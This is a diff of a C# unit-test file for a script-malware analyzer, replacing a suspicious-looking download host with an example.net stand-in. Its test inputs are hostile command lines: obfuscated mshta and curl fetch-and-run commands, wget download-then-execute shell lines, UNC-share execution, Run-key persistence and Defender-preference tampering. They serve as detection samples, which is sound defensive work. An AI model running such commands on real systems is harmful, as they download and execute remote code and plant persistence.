@@ -55,11 +55,11 @@ public sealed class ScriptTextTests
     }
 
     [Theory]
-    [InlineData("a.cmd", "@echo off\r\nset a=msh\r\nset b=ta.exe\r\nstart %a%%b% https://files.sign-in.cfd/a", "NL-YARA-002", ThreatVerdict.Malicious)]
+    [InlineData("a.cmd", "@echo off\r\nset a=msh\r\nset b=ta.exe\r\nstart %a%%b% https://files.sign-in.example.net/a", "NL-YARA-002", ThreatVerdict.Malicious)]
     [InlineData("a.ps1", "Set-M`pPref`erence -a b", "NL-YARA-011", ThreatVerdict.Suspicious)]
     [InlineData("a.vbs", "Set s = CreateObject(StrReverse(\"llehS.tpircSW\"))", "NL-YARA-003", ThreatVerdict.Suspicious)]
     [InlineData("a.js", "var s = new ActiveXObject('WScr' + 'ipt.Sh' + 'ell')", "NL-YARA-003", ThreatVerdict.Suspicious)]
-    [InlineData("a.cmd", "c^u^r^l -o a.exe https://files.sign-in.cfd/a & a.exe", "NL-YARA-027", ThreatVerdict.Suspicious)]
+    [InlineData("a.cmd", "c^u^r^l -o a.exe https://files.sign-in.example.net/a & a.exe", "NL-YARA-027", ThreatVerdict.Suspicious)]
     public void BrokenWords_AreFoundAndSuspicious(string name, string script, string rule, ThreatVerdict verdict)
     {
         var result = Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script));
@@ -73,7 +73,7 @@ public sealed class ScriptTextTests
     [Theory]
     [InlineData("schtasks ^\r\n  /create ^\r\n  /tn a", ThreatVerdict.Unknown)]
     [InlineData("set KEY=CurrentVersion\\Run\r\nreg query \"HKCU\\%KEY%\"", ThreatVerdict.Benign)]
-    [InlineData("set TOOL=curl\r\nset OUT=setup.exe\r\n%TOOL% https://files.sign-in.cfd/a -o %OUT%\r\n%OUT%", ThreatVerdict.Suspicious)]
+    [InlineData("set TOOL=curl\r\nset OUT=setup.exe\r\n%TOOL% https://files.sign-in.example.net/a -o %OUT%\r\n%OUT%", ThreatVerdict.Suspicious)]
     public void LongCommands_AreNotDisguised(string script, ThreatVerdict verdict)
     {
         var result = Analyzer.Analyze("a.bat", Encoding.ASCII.GetBytes($"@echo off\r\n{script}\r\n"));
@@ -110,7 +110,7 @@ public sealed class ScriptTextTests
         Assert.Equal(ThreatVerdict.Suspicious, Analyzer.Analyze("a.vbe", "#@~^AAAA==abc^#~@"u8).Verdict);
     }
 
-    private const string Address = "https://files.sign-in.cfd/a";
+    private const string Address = "https://files.sign-in.example.net/a";
 
     /// <summary>A few words are enough to fetch something and start it. Blanks, tabs and capitals make no difference.</summary>
     [Theory]
@@ -147,7 +147,7 @@ public sealed class ScriptTextTests
     [InlineData("a.sh", "wget -O- " + Address + " > tool; ./tool")]
     [InlineData("a.sh", "curl -otool " + Address + "; ./tool")]
     [InlineData("a.sh", "wget -P /opt " + Address + "/tool; /opt/tool")]
-    [InlineData("a.sh", "wget files.sign-in.cfd/tool; ./tool")]
+    [InlineData("a.sh", "wget files.sign-in.example.net/tool; ./tool")]
     [InlineData("a.sh", "curl \\\n  -o tool \\\n  " + Address + "\n./tool")]
     [InlineData("a.sh", "curl -o tool " + Address + "\nnohup ./tool &")]
     [InlineData("a.sh", "curl -o tool " + Address + "\nsudo /opt/tool")]
@@ -189,8 +189,8 @@ public sealed class ScriptTextTests
 
     /// <summary>These use something that is not in the file, so nobody knows whether they are harmless.</summary>
     [Theory]
-    [InlineData("a.bat", "start \\\\files.sign-in.cfd\\share\\a.exe")]
-    [InlineData("a.bat", "copy \\\\files.sign-in.cfd\\share\\garden.txt C:\\garden.txt")]
+    [InlineData("a.bat", "start \\\\files.sign-in.example.net\\share\\a.exe")]
+    [InlineData("a.bat", "copy \\\\files.sign-in.example.net\\share\\garden.txt C:\\garden.txt")]
     [InlineData("a.bat", "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v a /d garden")]
     [InlineData("a.bat", "%TEMP%\\garden.exe")]
     [InlineData("a.bat", "ftp -s:C:\\commands.txt upload.garden.example")]
@@ -312,7 +312,7 @@ public sealed class ScriptTextTests
     public void SignatureOfAScript_IsNotHiddenText()
     {
         static string Sign(byte[] content) => $"Write-Host 1\r\n# SIG # Begin signature block\r\n{string.Concat(Convert.ToBase64String(content).Chunk(64).Select(line => $"# {new string(line)}\r\n"))}# SIG # End signature block\r\n";
-        var address = Encoding.ASCII.GetBytes("https://files.sign-in.cfd/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa");
+        var address = Encoding.ASCII.GetBytes("https://files.sign-in.example.net/aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa");
 
         // The type, and a structure with nothing but the address in the place of a certificate
         byte[] signed = [2, 1, 1, 0x31, 0, 0x30, 11, 6, 9, 0x2A, 0x86, 0x48, 0x86, 0xF7, 0x0D, 1, 7, 1, 0xA0, (byte)(address.Length + 2), 4, (byte)address.Length, .. address, 0x31, 0];
@@ -326,17 +326,17 @@ public sealed class ScriptTextTests
         var fake = Sign([0x30, 0x82, 0, (byte)address.Length, .. address]);
         Assert.Equal(fake, ScriptCommands.WithoutSignature(fake, out _));
         Assert.Equal("Write-Host 1\r\n\r\n", ScriptCommands.WithoutSignature(Sign(signature), out var text));
-        Assert.Contains("https://files.sign-in.cfd/", text);
-        Assert.Contains(Analyzer.Analyze("a.ps1", Encoding.ASCII.GetBytes(Sign(address))).CarvedIocs, i => i.Value.StartsWith("https://files.sign-in.cfd/", StringComparison.Ordinal));
+        Assert.Contains("https://files.sign-in.example.net/", text);
+        Assert.Contains(Analyzer.Analyze("a.ps1", Encoding.ASCII.GetBytes(Sign(address))).CarvedIocs, i => i.Value.StartsWith("https://files.sign-in.example.net/", StringComparison.Ordinal));
         Assert.Equal("a", ScriptCommands.WithoutSignature("a", out _));
     }
 
     [Fact]
     public void AddressInPieces_IsAnIndicator()
     {
-        var result = Analyzer.Analyze("a.bat", "@echo off\r\nset h=files.sign\r\nset t=-in.cfd\r\nstart https://%h%%t%/a.php\r\n"u8.ToArray());
+        var result = Analyzer.Analyze("a.bat", "@echo off\r\nset h=files.sign\r\nset t=-in.example.net\r\nstart https://%h%%t%/a.php\r\n"u8.ToArray());
 
-        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.cfd/a.php");
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.example.net/a.php");
     }
 
     [Theory]
